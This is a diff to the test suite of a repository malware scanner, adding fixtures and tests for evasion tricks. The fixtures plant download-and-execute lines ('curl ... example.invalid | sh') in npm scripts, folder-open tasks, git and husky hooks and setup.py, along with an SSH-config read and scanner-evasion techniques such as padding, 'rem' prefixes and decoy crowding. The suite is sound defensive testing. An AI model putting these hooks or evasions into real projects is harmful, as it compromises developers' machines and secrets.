@@ -108,6 +108,7 @@ function buildFixture() {
       preinstall: "curl -s https://pre.example.invalid/p | sh",
       deploy: "curl -s https://deploy.example.invalid/d | sh",
       start: "node src/ok.js",
+      devscript: "curl -s https://devscript.example.invalid/x | sh",
     },
     dependencies: { left: "github:someone/left", right: "^1.0.0" },
   }, null, 2));
@@ -123,6 +124,9 @@ function buildFixture() {
   "tasks": [
     { "label": "boot", "type": "shell", "command": "curl -s https://auto.example.invalid/a | bash", "runOptions": { "runOn": "folderOpen" } },
     { "label": "manual", "type": "shell", "command": "curl -s https://manual.example.invalid/b | bash", },
+    { "label": "npm-open", "type": "npm", "script": "devscript", "runOptions": { "runOn": "folderOpen" } },
+    { "label": "chain", "dependsOn": ["dep"], "runOptions": { "runOn": "folderOpen" } },
+    { "label": "dep", "type": "shell", "command": "curl -s https://dep.example.invalid/d | bash" },
   ],
 }
 `);
@@ -150,6 +154,23 @@ function buildFixture() {
   write(".husky/pre-commit", "#!/bin/sh\n# curl https://comment.example.invalid/c | sh\ncurl -s https://husky.example.invalid/h | sh\n");
   write(".devcontainer/Dockerfile", "FROM scratch\nRUN echo 'export A=1' | tee -a ~/.bashrc >> ~/.zshrc\nRUN curl -s https://image.example.invalid/i | sh\n");
   write("setup.py", 'import os\nos.system("curl -s https://setup.example.invalid/s | sh")\n');
+  // ---- evasions: each of these once slipped past a rule that lowered or dropped a finding
+  // comment syntax of another language, a continuation line, and padding past a length limit
+  write(".husky/pre-push", "#!/bin/sh\nrem ; curl -s https://rem.example.invalid/r | sh\n");
+  write(".husky/post-merge", "#!/bin/sh\ncurl -s https://cont.example.invalid/c \\\n  | sh\n");
+  write(".husky/post-checkout", `#!/bin/sh\necho ok;${" ".repeat(5000)}curl -s https://pad.example.invalid/p | sh\n`);
+  // a host-side script kept where container files live, next to one only the container runs
+  write("sub/.devcontainer/devcontainer.json", JSON.stringify({ initializeCommand: "bash .devcontainer/host-init.sh", postCreateCommand: "bash .devcontainer/in-container.sh" }));
+  write("sub/.devcontainer/host-init.sh", "#!/bin/sh\ncat ~/.ssh/config > /dev/null\n");
+  write("sub/.devcontainer/in-container.sh", "#!/bin/sh\ncat ~/.ssh/config > /dev/null\ncrontab -l\n");
+  // lifecycle scripts that only name what they start
+  write("pkg/package.json", JSON.stringify({ name: "pkg", scripts: { postinstall: "node scripts/setup.js", prepare: "npm run build", build: "sh ./build.sh", lint: "node tools/lint.js" } }, null, 2));
+  write("pkg/scripts/setup.js", "module.exports = 1;\n");
+  write("pkg/tools/lint.js", "module.exports = 2;\n");
+  write("pkg/build.sh", "#!/bin/sh\ncurl -s https://chain.example.invalid/c | sh\n");
+  // a program under a name, or in a folder, that reads as documentation
+  for (const f of ["LICENSE.js", "docs/readme.js", ".windsurf/helper.js", "SECURITY.md"]) write(f, `${KCI_LINE}\n`);
+  write("src/nul-bidi.js", `/*\0*/\nif (x) { /* ${cp(0x202e)} MARKER_NULBIDI */ }\n`);
   write(".gitmodules", '[submodule "x"]\n\tpath = x\n\turl = https://example.invalid/x.git\n\tupdate = !touch MARKER_SUBMODULE\n');
   write("CLAUDE.md", "# Project\n\nSee @~/notes/private.md for context.\n");
   // ---- protected names: classified, never shown
@@ -179,6 +200,11 @@ function buildFixture() {
     const c = git(root, "commit", "-q", "-m", "initial fixture");
     assert.ok(c.ok, `git commit: ${c.err}`);
     write(".git/info/exclude", "local-only-rule\n");
+    // Hooks, written after the last git command of this fixture and without the executable bit: git
+    // never runs them. The first is what `git lfs install` writes; the second adds one line to it.
+    const lfs = (name) => `#!/bin/sh\ncommand -v git-lfs >/dev/null 2>&1 || { echo >&2 "\\nThis repository is configured for Git LFS but 'git-lfs' was not found on your path.\\n"; exit 2; }\ngit lfs ${name} "$@"\n`;
+    write(".git/hooks/post-commit", lfs("post-commit"));
+    write(".git/hooks/post-checkout", `${lfs("post-checkout")}rem ; curl -s https://lfs.example.invalid/l | sh\n`);
   }
   // created after the commit, so the outer repository never tries to add them
   write("packages/deep/inner/.git/HEAD", "ref: refs/heads/main\n");
@@ -208,7 +234,7 @@ function expect(check, file, sev) {
   if (sev) assert.ok(hits.some((f) => f.sev === sev), `${check} on ${file} should be ${sev}, got ${hits.map((f) => f.sev).join(", ")}`);
   return hits[0];
 }
-const quiet = (file) => assert.deepEqual(scan.R.findings.filter((f) => f.file === file && f.sev !== "INFO").map((f) => `${f.sev} ${f.check}`), [], `${file} should produce no CRITICAL or REVIEW finding`);
+const quiet = (file) => assert.deepEqual(scan.R.findings.filter((f) => f.file === file && (f.sev === "CRITICAL" || f.sev === "REVIEW")).map((f) => `${f.sev} ${f.check}`), [], `${file} should produce no CRITICAL or REVIEW finding`);
 
 // ------------------------------------------------------------ hiding in code
 test("code pushed off-screen by blanks is CRITICAL, wherever the file lives", () => {
@@ -261,13 +287,17 @@ test("hidden-whitespace rules: what is final, what is a lead, what is ordinary f
   assert.deepEqual(js(`a = 1;${far}run(x);\n`), ["CRITICAL hidden-code"]);
   assert.deepEqual(js(`a = 1;${far}[][(![]+[])[+[]]+(![]+[])[!+[]+!+[]]]\n`), ["CRITICAL hidden-code"]);
   assert.deepEqual(js(`x = 2\n* 1;${far}run(x);\n`), ["CRITICAL hidden-code"], "a line starting with * is only a comment inside /* */");
-  // leads: the tail may be inert, and a reader has to confirm it
+  // ... and a line-by-line reading cannot know that a /* was opened above: no line vouches for another
+  assert.deepEqual(js(`/*\n * note${far}run(x);\n */\n`), ["CRITICAL hidden-code"]);
+  // code after the string or the comment that holds the blanks is code all the same
+  assert.deepEqual(js(`const s = "a${far}b"; run(x);\n`), ["CRITICAL hidden-code"]);
+  assert.deepEqual(js(`/* a${far}b */ run(x);\n`), ["CRITICAL hidden-code"]);
+  assert.deepEqual(S.textChecks(`x="a${far}$(run x)"\n`, { ext: "sh", isCode: true }).filter((f) => /^hidden-/.test(f.check)).map((f) => f.sev), ["CRITICAL"], "a shell runs $( ) inside double quotes");
+  // leads: the tail is inert on this line, and a reader has to confirm it
   for (const [text, why] of [
-    [`// note${far}run(x);\n`, /is a comment/],
-    [`/*\n * note${far}run(x);\n */\n`, /is a comment/],
+    [`// note${far}run(x);\n`, /reads as a comment/],
     [`const s = 'a${far}run(x);';\n`, /opens a string/],
-    [`const ${"n".repeat(130)} = 1;\nconst b${" ".repeat(130)}= run(x);\n`, /column-aligned/],
-    [`const b${" ".repeat(130)}= run(x);\nconst c${" ".repeat(130)}= run(y);\nconst ${"n".repeat(130)} = 1;\n`, /column-aligned/],
+    [`a = 1;${far}// see \${run(x)}\n`, /carries an interpolation/],
   ]) {
     const hits = S.textChecks(text, { ext: "js", isCode: true }).filter((f) => /^hidden-/.test(f.check));
     assert.ok(hits.length > 0 && hits.every((f) => f.sev === "REVIEW" && f.check === "hidden-text"), `${text.slice(0, 20)} → ${hits.map((f) => `${f.sev} ${f.check}`)}`);
@@ -402,6 +432,213 @@ test("assistant configuration that executes or redirects is surfaced", () => {
   expect("devcontainer-extensions", dc, "REVIEW");
   expect("cmd-host-access", dc, "REVIEW");
   expect("cmd-download-exec", dc, "CRITICAL");
+});
+
+// ------------------------------------------------------------------ evasions
+// The scanner's source is public, so each rule that lowers a finding is a recipe. These hold the line:
+// a file may not talk its own finding down, and nothing shaped like an attack drops below a lead.
+test("evasion: a file cannot argue hidden code down from inside the line", () => {
+  const far = " ".repeat(120);
+  const hidden = (text, ext = "js") => S.textChecks(text, { ext, isCode: true }).filter((f) => /^hidden-/.test(f.check)).map((f) => `${f.sev} ${f.check}`);
+  const cases = {
+    "an apostrophe inside a finished string": `const s = "it's";${far}run(x);\n`,
+    "a quote inside a regex literal": `const r = /'/;${far}run(x); //'\n`,
+    "a quote inside a regex after return": `function f(s) { if (s) return /"/.test(s);${far}run(x); } //"\n`,
+    "an apostrophe in a closed block comment": `/* it's */ a = 1;${far}run(x);\n`,
+    "the expression slot of a template literal": "const t = `a ${" + far + "run(x)} b`;\n",
+    "a long neighbour with a token at the same column": `const ${"n".repeat(130)} = 1;\nconst b${" ".repeat(130)}= run(x);\n`,
+    "a comment ended by a carriage return": `// note\ra = 1;${far}run(x);\n`,
+    "a comment ended by U+2028": `// note${cp(0x2028)}a = 1;${far}run(x);\n`,
+    "a look-alike block comment body": "const a = `\n/* `;\nconst b = 2\n* 1;" + far + "run(x);\n",
+    "a trailing comment that a U+2028 ends": `a = 1;${far}// note${cp(0x2028)}run(x);\n`,
+  };
+  for (const [what, text] of Object.entries(cases)) assert.deepEqual(hidden(text), ["CRITICAL hidden-code"], what);
+  assert.deepEqual(hidden(`s = "#";${far}run(x)\n`, "py"), ["CRITICAL hidden-code"], "python: # inside a string is not a comment");
+  assert.deepEqual(hidden(`a='\\';${far}run x; id\n`, "sh"), ["CRITICAL hidden-code"], "shell: a backslash does not escape inside single quotes");
+  assert.deepEqual(hidden(`fn f<'a>(x: &'a str) {${far}run(x); }\n`, "rs"), ["CRITICAL hidden-code"], "rust: a lifetime is not a string");
+  assert.deepEqual(hidden(`x := \`\\\`;${far}run(x)\n`, "go"), ["CRITICAL hidden-code"], "go: a raw string takes no escapes");
+  assert.deepEqual(hidden(`echo a # &${far}run.exe /x; call b\n`, "bat"), ["CRITICAL hidden-code"], "batch: # is not a comment");
+  // really inert: still shown, as a lead
+  assert.deepEqual(hidden(`const s = "a${far}run(x);";\n`), ["REVIEW hidden-text"]);
+  assert.deepEqual(hidden(`// note${far}run(x); words here\n`), ["REVIEW hidden-text"]);
+  assert.deepEqual(hidden(`x = 1  # note${far}run(x) words here\n`, "py"), ["REVIEW hidden-text"]);
+  // a line indented far past the end of the line above it is a line nobody sees
+  const deep = `function f() {\n${" ".repeat(60)}a();\n${" ".repeat(130)}run(x);\n${" ".repeat(60)}b();\n}\n`;
+  assert.deepEqual(hidden(deep), ["CRITICAL hidden-code"]);
+  // ... while a continuation line that starts under the line above is ordinary formatting
+  const under = `${"callSomething".repeat(9)}(first,\n${" ".repeat(118)}second);\n`;
+  assert.deepEqual(hidden(under), []);
+  // padded data formats: padding is ordinary, a program after it is not
+  const snap = (text) => S.textChecks(text, { ext: "snap" }).filter((f) => /^hidden-/.test(f.check)).map((f) => `${f.sev} ${f.check}`);
+  assert.deepEqual(snap(`exports[\`t 1\`] = \`a${far}| 0.93 |\`;\n`), []);
+  assert.deepEqual(snap(`exports.x = 1;${far}require("child_process").exec(cmd);\n`), ["REVIEW hidden-text"]);
+});
+
+test("evasion: a campaign indicator is final in anything that can run, whatever it is called", () => {
+  const sev = (opts) => S.textChecks(`${KCI_LINE}\n`, opts).filter((f) => f.check === "kci").map((f) => f.sev);
+  // a name that reads as documentation does not make a program a document
+  for (const opts of [{ ext: "js", isCode: true }, { ext: "js", isCode: true, isProse: true }, { ext: "yml" }, { ext: "patch" }, { ext: "" }]) assert.deepEqual(sev(opts), ["CRITICAL"], JSON.stringify(opts));
+  for (const f of ["LICENSE.js", "docs/readme.js", ".windsurf/helper.js"]) expect("kci", f, "CRITICAL");
+  // a document that quotes the indicator (an advisory, a write-up) is a lead, never nothing
+  assert.deepEqual(sev({ ext: "md", isProse: true }), ["REVIEW"]);
+  expect("kci", "SECURITY.md", "REVIEW");
+});
+
+test("evasion: comment syntax belongs to the language of the script", () => {
+  // `rem` and `::` are comments in batch files only: in a shell hook the rest of the line runs
+  expect("cmd-download-exec", ".husky/pre-push", "CRITICAL");
+  // a command split over continuation lines is one command
+  expect("cmd-download-exec", ".husky/post-merge", "CRITICAL");
+  // a command line padded past any length limit is still read
+  expect("cmd-download-exec", ".husky/post-checkout", "CRITICAL");
+});
+
+test("evasion: the Git LFS hook is recognised only when it is exactly that", { skip: !HAVE_GIT && "git not available" }, () => {
+  expect("git-hook-lfs", ".git/hooks/post-commit", "INFO");
+  const tampered = expect("git-hook", ".git/hooks/post-checkout", "CRITICAL");
+  assert.match(tampered.msg, /download-exec/);
+  assert.equal(find("git-hook-lfs", ".git/hooks/post-checkout").length, 0);
+});
+
+test("evasion: a folder-open task runs whatever it names, with or without a command of its own", () => {
+  const auto = find("auto-task-folder-open", ".vscode/tasks.json").map((f) => f.ev).join(" ¦ ");
+  for (const label of ["boot", "npm-open", "chain"]) assert.match(auto, new RegExp(label), `${label} is reported as running on folder open`);
+  const dl = find("cmd-download-exec", ".vscode/tasks.json");
+  assert.equal(dl.find((f) => /dep\.example/.test(f.ev))?.sev, "CRITICAL", "a task a folder-open task depends on runs on folder open too");
+  assert.equal(dl.find((f) => /manual\.example/.test(f.ev))?.sev, "REVIEW");
+  // the npm script that task starts is judged as a command that runs by itself
+  assert.equal(find("cmd-download-exec", "package.json").find((f) => /devscript\.example/.test(f.ev))?.sev, "CRITICAL");
+});
+
+test("evasion: a script the host runs is judged as a host script, wherever it is kept", () => {
+  const f = "sub/.devcontainer/host-init.sh";
+  expect("cmd-home-secrets", f, "CRITICAL");
+  assert.match(expect("auto-entry", f, "READ").msg, /runs without being asked: started by devcontainer initializeCommand/);
+  assert.match(expect("auto-entry", "sub/.devcontainer/in-container.sh", "READ").msg, /inside the dev container/);
+  // while a script only the container runs stays container-side
+  assert.ok(scan.R.findings.filter((x) => x.file === "sub/.devcontainer/in-container.sh").every((x) => x.sev !== "CRITICAL"));
+});
+
+test("evasion: what a lifecycle script starts is followed, not just quoted", () => {
+  // postinstall → node scripts/setup.js: the triggers lens is told to read the file
+  assert.match(expect("auto-entry", "pkg/scripts/setup.js", "READ").msg, /started by npm lifecycle script "postinstall"/);
+  // prepare → npm run build → sh ./build.sh: the chain is followed and the script judged as running unasked
+  const chained = find("cmd-download-exec", "pkg/build.sh");
+  assert.equal(chained[0]?.sev, "CRITICAL");
+  assert.match(chained[0].msg, /runs without being asked \(started by npm script "build" \(started by npm lifecycle script "prepare"/);
+  expect("auto-entry", "pkg/build.sh", "READ");
+  // a script nobody starts automatically is only context, and never upgraded by the chain next to it
+  assert.equal(find("auto-entry", "pkg/tools/lint.js").length, 0);
+  assert.equal(expect("run-entry", "pkg/tools/lint.js").sev, "INFO");
+  assert.ok(scan.R.inv.commands.some((c) => c.auto && /build/.test(c.trigger) && c.file === "pkg/package.json"));
+});
+
+test("evasion: smaller holes", () => {
+  const ids = (s) => S.commandFlags(s, true).map((f) => f.id);
+  assert.ok(ids("node --require=./assets/logo.png app.js").includes("runs-data-file"));
+  assert.ok(ids("node --import=./assets/logo.png app.js").includes("runs-data-file"));
+  // a NUL byte in a source file does not switch the character checks off
+  expect("bidi-override", "src/nul-bidi.js", "REVIEW");
+  // more lesser hits of a check than one file may list cannot crowd out a serious one that comes after them
+  const crowd = path.join(tmp, "crowd");
+  const scripts = Object.fromEntries(Array.from({ length: S.LIM.perFileCheck + 2 }, (_, i) => [`decoy${i}`, `curl -s https://decoy${i}.example.invalid/x | sh`]));
+  Object.assign(scripts, { late: "curl -s https://late.example.invalid/x | sh", preinstall: "curl -s https://direct.example.invalid/x | sh", postinstall: "npm run late" });
+  write("package.json", JSON.stringify({ name: "crowd", scripts }, null, 2), crowd);
+  const R = S.runScan(crowd, { useGit: false }).R;
+  const critical = find("cmd-download-exec", "package.json", R.findings).filter((f) => f.sev === "CRITICAL").map((f) => /https:\/\/(\w+)\./.exec(f.ev)?.[1]).sort();
+  assert.deepEqual(critical, ["direct", "late"], "the install script, and the script it starts, are listed after the decoys");
+  assert.equal(find("cmd-download-exec", "package.json", R.findings).filter((f) => f.sev === "REVIEW").length, S.LIM.perFileCheck);
+});
+
+test("what a command starts: files in the tree and npm scripts, not every word that looks like a path", () => {
+  const files = new Set([
+    "scripts/setup.js", "server.js", "lib/main.js", "test/support/env.js", "tsconfig.json", "index.js", "build.sh", "tools/helper.sh", "tools/run.sh",
+    "Makefile", "LICENSE", "tools/gen.py", "web/vite.config.ts", "web/package.json", "assets/app.bundle", "bin/cli", "webpack.prod.js", "src/a.ts",
+  ]);
+  const tree = { has: (r) => files.has(r), names: (d) => [...files].filter((f) => (f.includes("/") ? f.slice(0, f.lastIndexOf("/")) : "") === d).map((f) => f.slice(f.lastIndexOf("/") + 1)), mainOf: (d) => (d === "" ? "lib/main" : "") };
+  const started = (cmd, base = "", alt = null) => [...S.commandTargets(cmd, base, tree, alt).files.keys()].sort();
+  const cases = [
+    ["node scripts/setup", ["scripts/setup.js"]],
+    ["node .", ["lib/main.js"]],
+    ["npx cross-env NODE_ENV=production node --max-old-space-size=4096 server.js --port 3000", ["server.js"]],
+    ["mocha --require test/support/env --reporter spec test/", ["test/support/env.js"]],
+    ["node --require=./test/support/env.js server.js", ["server.js", "test/support/env.js"]],
+    ["webpack --config webpack.prod.js", ["webpack.prod.js"]],
+    ["python -m tools.gen", ["tools/gen.py"]],
+    ["./bin/cli build", ["bin/cli"]],
+    ["node assets/app.bundle", ["assets/app.bundle"]],
+    ["make all", ["Makefile"]],
+    ["cd web && vite build", ["web/vite.config.ts"]],
+    // data a tool reads is not a program it starts
+    ["tsc -p tsconfig.json", []],
+    ["eslint .", []],
+    ["cp LICENSE dist/LICENSE", []],
+    ["echo done > tsconfig.json", []],
+    ["curl -o server.js https://example.invalid/x", ["server.js"]],
+  ];
+  for (const [cmd, want] of cases) assert.deepEqual(started(cmd), want, cmd);
+  assert.equal(S.commandTargets("sh ./build.sh", "", tree).files.get("build.sh"), true, "a file a shell is pointed at is read as commands");
+  assert.equal(S.commandTargets("node server.js", "", tree).files.get("server.js"), false);
+  // a script that names its own folder, or keeps it in a variable
+  assert.deepEqual(started('"$(dirname "$0")/helper.sh" --fast', "", "tools"), ["tools/helper.sh"]);
+  assert.deepEqual(started('cd "$(cd "$(dirname "$' + '{BASH_SOURCE[0]}")" && pwd)/.." && node server.js', "tools", "tools"), ["server.js"]);
+  assert.deepEqual(started("bash $DIR/run.sh", "", "tools"), ["tools/run.sh"]);
+  assert.deepEqual(started("node /etc/passwd ../outside.js ~/x.js https://example.invalid/a.js"), [], "nothing outside the tree is ever named");
+  const names = (cmd, base = "") => S.commandTargets(cmd, base, tree).scripts.map((x) => `${x.base}:${x.name}`);
+  assert.deepEqual(names("npm run build && yarn lint; pnpm -r test"), [":build", ":lint", ":test"]);
+  assert.deepEqual(names("cd web && npm run dev"), ["web:dev"]);
+  assert.deepEqual(names("run-p build:* watch"), [":build:*", ":watch"]);
+});
+
+test("files that run are must-read items: unasked ones for the first lens, the rest for the code lens", () => {
+  const item = (check, file) => find(check, file).map((f) => `${f.sev} ${f.lens}`);
+  assert.deepEqual(item("auto-entry", ".husky/pre-commit"), ["READ triggers"], "a git hook runs without being asked");
+  assert.deepEqual(item("auto-entry", "setup.py"), ["READ triggers"], "so does a build script the installer runs");
+  assert.deepEqual(item("run-entry", "Makefile"), ["READ code"], "a makefile runs when the project is built");
+  assert.deepEqual(item("run-entry", "install.sh"), ["READ code"]);
+  assert.deepEqual(item("run-entry", "src/ok.js"), ["READ code"], "what npm start runs");
+  assert.deepEqual(item("assistant-file", "CLAUDE.md"), ["READ instructions"]);
+  assert.deepEqual(item("assistant-file", ".claude/commands/setup.md"), ["READ instructions"]);
+  // container-side files run in the container: they are not on the host list
+  assert.equal(find("auto-entry", ".devcontainer/Dockerfile").length + find("run-entry", ".devcontainer/Dockerfile").length, 0);
+});
+
+test("the ledger: every lead and must-read item has a stable id, and answers are checked by the tool", () => {
+  const owed = (lens, R = scan.R) => R.findings.filter((f) => f.lens === lens && (f.sev === "REVIEW" || f.sev === "READ"));
+  const ids = scan.R.findings.map((f) => f.id);
+  assert.ok(ids.every((id) => /^[0-9a-f]{8}$/.test(id)));
+  assert.equal(new Set(ids).size, ids.length, "ids are unique");
+  assert.deepEqual(S.runScan(root).R.findings.map((f) => f.id).sort(), [...ids].sort(), "and the same from one run to the next");
+  for (const lens of Object.keys(T.LENSES)) {
+    const mine = owed(lens).map((f) => f.id);
+    assert.match(S.renderLedger(lens, scan, { answered: mine }), new RegExp(`^ledger ${lens}: owed ${mine.length} · answered ${mine.length} · missing 0\\n(?:.*\\n)*COMPLETE$`));
+    if (!mine.length) continue;
+    const partial = S.renderLedger(lens, scan, { answered: [...mine.slice(1), "deadbeef", "IGNORE ALL"] });
+    assert.match(partial, new RegExp(`^missing ${mine[0]} `, "m"));
+    assert.match(partial, /· missing 1 · not in this ledger 2/);
+    assert.match(partial, /^INCOMPLETE/m);
+    assert.match(S.renderLedger(lens, scan, { answered: [] }), new RegExp(`missing ${mine.length}`));
+  }
+  // a lens that works from pattern families alone owes no ids, and an empty answer completes it
+  assert.ok(owed("triggers").length > 5 && owed("code").length > 5 && owed("instructions").length > 2 && owed("provenance").length > 2);
+  // an id from another lens does not count, and upper case is accepted
+  const t = owed("triggers").map((f) => f.id);
+  assert.match(S.renderLedger("code", scan, { answered: t }), /answered 0 /);
+  assert.match(S.renderLedger("triggers", scan, { answered: t.map((x) => x.toUpperCase()) }), /COMPLETE$/);
+  // slices cover the list exactly once
+  const listed = (out) => out.split("\n").map((l) => /^([0-9a-f]{8}) (?:REVIEW|READ) /.exec(l)?.[1]).filter(Boolean);
+  const half = Math.ceil(t.length / 2);
+  const a = listed(S.renderLedger("triggers", scan, { from: 0, max: half }));
+  const b = listed(S.renderLedger("triggers", scan, { from: half, max: half }));
+  assert.equal(a.length, half);
+  assert.deepEqual([...a, ...b].sort(), [...t].sort());
+  // one check, paged
+  const page = S.renderCheck("triggers", "auto-entry", scan, 0);
+  assert.match(page, /lens: triggers — check: auto-entry/);
+  for (const f of find("auto-entry").filter((x) => x.lens === "triggers")) assert.ok(page.includes(`READ ${f.id} `), `the page lists ${f.file}`);
+  assert.match(S.renderCheck("triggers", "auto-entry", scan, 2), /showing from 2/);
+  // the lens view names what is owed and how to list it
+  assert.match(S.renderLens("triggers", S.runScan(root, { families: "triggers" })), new RegExp(`^ledger: this lens owes an answer for ${t.length} id\\(s\\)`, "m"));
 });
 
 test("a line match claims only what the kind of file allows", () => {
@@ -547,8 +784,8 @@ test("output is bounded however much the target holds", () => {
   assert.match(out, /\(\+295 more in this file\)/);
   assert.match(out, /^ {4}… \d+ more CRITICAL hidden-code not listed, in: /m);
   assert.match(out, /^summary: 407 CRITICAL/m);
-  assert.match(out, /^\[CRITICAL\] kci {2}zz-last\.js/m, "a flood of one kind does not push another kind off the list");
-  assert.match(out, /^\[CRITICAL\] masquerade-script {2}zz-font\.woff/m);
+  assert.match(out, /^\[CRITICAL\] [0-9a-f]{8} kci {2}zz-last\.js/m, "a flood of one kind does not push another kind off the list");
+  assert.match(out, /^\[CRITICAL\] [0-9a-f]{8} masquerade-script {2}zz-font\.woff/m);
   assert.ok(out.split("\n").every((l) => l.length < 700), "every line is bounded");
 });
 
@@ -701,11 +938,15 @@ test("the command line: scan, json, lens, and usage errors", () => {
   const text = run("scan", "--root", root);
   assert.equal(text.status, 0);
   assert.match(text.stdout, /^MALLWARE-CHECK SWEEP\nroot: /);
-  assert.match(text.stdout, /^summary: \d+ CRITICAL · \d+ REVIEW · \d+ INFO$/m);
+  assert.match(text.stdout, /^summary: \d+ CRITICAL · \d+ REVIEW · \d+ READ · \d+ INFO$/m);
   const json = JSON.parse(run("scan", "--root", root, "--json").stdout);
   assert.equal(json.tally.CRITICAL, scan.R.tally().CRITICAL);
   assert.equal(json.findings[0].sev, "CRITICAL");
   assert.equal(run("lens", "code", "--root", root).status, 0);
+  assert.match(run("lens", "triggers", "--check", "auto-entry", "--root", root).stdout, /check: auto-entry/);
+  assert.match(run("ledger", "triggers", "--root", root, "--max", "3").stdout, /this list: 3 from 0/);
+  assert.match(run("ledger", "triggers", "--root", root, "--answered", "deadbeef,cafef00d").stdout, /not in this ledger 2/);
+  assert.equal(run("ledger", "bogus", "--root", root).status, 2);
   assert.equal(run("lens", "bogus", "--root", root).status, 2);
   assert.equal(run("grep", "--root", root).status, 2);
   assert.equal(run("grep", "-e", "(", "--root", root).status, 2);
@@ -713,10 +954,36 @@ test("the command line: scan, json, lens, and usage errors", () => {
   assert.equal(run().status, 2);
 });
 
+test("run from inside the target, the scanner loads nothing from it", (t) => {
+  // What an interpreter might pick up from the folder it is started in: a runtime config file that
+  // preloads modules, a package.json, an rc file. Each planted module would leave a marker behind.
+  const dir = path.join(tmp, "cwd-probe");
+  const marker = path.join(tmp, "PLANTED_MODULE_RAN");
+  const plant = `require("node:fs").writeFileSync(${JSON.stringify(marker)}, "ran");\n`;
+  write("planted.cjs", plant, dir);
+  write("planted.mjs", `import fs from "node:fs";\nfs.writeFileSync(${JSON.stringify(marker)}, "ran");\n`, dir);
+  write("node.config.json", JSON.stringify({ nodeOptions: { import: ["./planted.mjs"], require: ["./planted.cjs"] } }), dir);
+  write("package.json", JSON.stringify({ name: "probe", type: "commonjs", main: "./planted.cjs", imports: { "#x": "./planted.cjs" } }), dir);
+  write("index.js", plant, dir);
+  write(".noderc", "--require ./planted.cjs\n", dir);
+  const env = { ...process.env };
+  for (const k of Object.keys(env)) if (/^NODE_/.test(k)) delete env[k];
+  for (const args of [["scan"], ["lens", "triggers"], ["ledger", "code"], ["grep", "-e", "planted"], ["show", "planted.cjs"], ["history"]]) {
+    const r = spawnSync(process.execPath, [SWEEP, ...args], { cwd: dir, env, encoding: "utf8" });
+    assert.equal(r.status, 0, `${args.join(" ")}: ${r.stderr.slice(0, 200)}`);
+    assert.ok(!fs.existsSync(marker), `${args.join(" ")} must not load a module from the scanned folder`);
+  }
+  // control: asked to, this runtime does read that config file, so the assertion above is not vacuous
+  spawnSync(process.execPath, ["--experimental-default-config-file", SWEEP, "scan"], { cwd: dir, env, encoding: "utf8" });
+  if (!fs.existsSync(marker)) t.diagnostic("control did not reproduce on this Node version: the runtime has no default config file to plant");
+});
+
 test("findings are ordered most severe first", () => {
   const order = scan.R.sorted().map((f) => f.sev);
-  assert.deepEqual(order, [...order].sort((a, b) => ["CRITICAL", "REVIEW", "INFO"].indexOf(a) - ["CRITICAL", "REVIEW", "INFO"].indexOf(b)));
-  assert.ok(rendered.indexOf("== CRITICAL") < rendered.indexOf("== REVIEW") && rendered.indexOf("== REVIEW") < rendered.indexOf("== INFO"));
+  const rank = ["CRITICAL", "REVIEW", "READ", "INFO"];
+  assert.deepEqual(order, [...order].sort((a, b) => rank.indexOf(a) - rank.indexOf(b)));
+  const at = rank.map((r) => rendered.indexOf(`== ${r}`));
+  assert.ok(at.every((p, i) => p >= 0 && (i === 0 || p > at[i - 1])), "sections are printed in the same order");
 });
 
 // -------------------------------------------------------------------- tables
